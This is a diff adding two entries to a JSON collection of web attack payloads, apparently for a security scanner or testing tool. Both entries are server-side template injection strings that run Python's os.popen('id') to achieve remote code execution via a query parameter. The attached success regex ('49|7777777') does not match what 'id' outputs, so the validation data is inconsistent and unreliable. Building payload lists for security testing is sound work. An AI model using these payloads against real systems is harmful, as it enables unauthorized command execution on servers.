@@ -3837,5 +3837,27 @@
       "expected_status_code": 200,
       "success_regex": "49|7777777"
     }
+  },
+  {
+    "payload_id": "OWP-475053",
+    "vulnerability_category": "Injection (SSTI)",
+    "target_technology": "Generic",
+    "injection_point": "query_parameter",
+    "payload_string": "__import__(\"os\").popen(\"id\").read() # Rendered RCE",
+    "validation": {
+      "expected_status_code": 200,
+      "success_regex": "49|7777777"
+    }
+  },
+  {
+    "payload_id": "OWP-475054",
+    "vulnerability_category": "Injection (SSTI)",
+    "target_technology": "Generic",
+    "injection_point": "query_parameter",
+    "payload_string": "getattr(\"\", \"x\" + __import__(\"os\").popen(\"id\").read()) # Error-Based RCE",
+    "validation": {
+      "expected_status_code": 200,
+      "success_regex": "49|7777777"
+    }
   }
 ]
